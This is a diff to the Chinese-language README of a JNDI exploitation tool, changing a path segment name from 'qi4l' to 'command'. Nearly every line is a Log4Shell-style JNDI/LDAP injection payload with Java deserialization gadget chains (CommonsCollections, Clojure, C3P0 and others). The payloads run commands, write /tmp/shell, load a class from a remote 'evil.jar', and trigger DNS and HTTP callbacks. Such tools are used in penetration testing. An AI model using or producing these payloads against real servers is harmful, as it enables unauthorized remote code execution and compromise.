@@ -42,12 +42,12 @@ java -jar JNDIExploit-[version].jar --jndi -i 127.0.0.1
     + 原理：通过延迟等方法来确定唯一正确的 fd 文件;
     + 不会影响访问网站的其他用户，也不会导致应用崩溃;
   * ```AllEcho```: 自动选择命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-  * ```qi4l```：用于执行命令，如果命令有特殊字符，支持对命令进行 Base64编码后传输
+  * ```command```：用于执行命令，如果命令有特殊字符，支持对命令进行 Base64编码后传输
 
 + 直接命令执行示例：
 ```
 {{url
-  (${jndi:ldap://0.0.0.0:1389/TomcatBypass/qi4l/Base64/{{base64
+  (${jndi:ldap://0.0.0.0:1389/TomcatBypass/command/Base64/{{base64
       (ping xxx.dnstunnel.run)
   }}})
 }}
@@ -153,7 +153,7 @@ TS ：Thread Sleep - 通过 Thread.sleep() 的方式来检查是否存在反序�
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/command/Base64/{{base64
         (TS-10)
     }}})
 }}
@@ -166,7 +166,7 @@ RC ：Remote Call - 通过 URLClassLoader.loadClass()
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/command/Base64/{{base64
         (RC-http://xxxx.com/evil.jar#EvilClass)
     }}})
 }}
@@ -176,7 +176,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/command/Base64/{{base64
         (WF-/tmp/shell#123)
     }}})
 }}
@@ -186,7 +186,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/Clojure/command/Base64/{{base64
         (whoami)
     }}})
 }}
@@ -206,7 +206,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/C3P04/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/C3P04/command/Base64/{{base64
         ([base64_encoded_cmd])
     }}})
 }}
@@ -236,7 +236,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/SignedObject/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/SignedObject/command/Base64/{{base64
         (CC:commonscollections6:{{base64
             (open -a Calculator.app)
         }}1::10000)
@@ -326,7 +326,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ```
 {{url
-  (${jndi:ldap://0.0.0.0:1389/Deserialization/[GadgetType]/qi4l/Base64/{{base64
+  (${jndi:ldap://0.0.0.0:1389/Deserialization/[GadgetType]/command/Base64/{{base64
       (base64_encoded_cmd#-a -o)
   }}})
 }}
@@ -352,7 +352,7 @@ TS ：Thread Sleep - 通过 Thread.sleep() 的方式来检查是否存在反序�
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
         (TS-10)
     }}})
 }}
@@ -363,7 +363,7 @@ RC ：Remote Call - 通过 URLClassLoader.loadClass()
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
         (RC-http://xxxx.com/evil.jar#EvilClass)
     }}})
 }}
@@ -373,7 +373,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
         (WF-/tmp/shell#d2hvYW1p)
     }}})
 }}
@@ -384,7 +384,7 @@ PB ：ProcessBuilder 通过 ProcessBuilder.start() 来执行系统命令，使�
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
         (PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==)
     }}})
 }}
@@ -395,7 +395,7 @@ SE-d2hvYW1
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
         (SE-d2hvYW1)
     }}})
 }}
@@ -405,7 +405,7 @@ DL ：DNS LOG - 通过 InetAddress.getAllByName() 来触发 DNS 解析，使用�
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
         (DL-xxxdnslog.cn)
     }}})
 }}
@@ -415,7 +415,7 @@ HL ：HTTP LOG - 通过 URL.getContent() 来触发 HTTP LOG，使用命令 HL-ht
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
         (HL-http://xxx.com)
     }}})
 }}
@@ -425,7 +425,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
         (BC-$BCEL$xxx)
     }}})
 }}
@@ -435,7 +435,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections1/command/Base64/{{base64
         (whoami)
     }}})
 }}
@@ -447,7 +447,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections3/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections3/command/Base64/{{base64
         (whoami)
     }}})
 }}
@@ -466,7 +466,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 
 ```
 {{url
-  (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections3/qi4l/Base64/{{base64
+  (${jndi:ldap://0.0.0.0:1389/Deserialization/CommonsCollections3/command/Base64/{{base64
       (LF#/tmp/evil.class-org)
   }}})
 }}
@@ -487,7 +487,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/URLDNS/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/URLDNS/command/Base64/{{base64
         (all:xxxxxx.dns.log)
     }}})
 }}
@@ -521,7 +521,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 
 ```
 {{url
-    (${jndi:ldap://0.0.0.0:1389/Deserialization/自定义链子的类名/qi4l/Base64/{{base64
+    (${jndi:ldap://0.0.0.0:1389/Deserialization/自定义链子的类名/command/Base64/{{base64
         (whoami)
     }}})
 }}
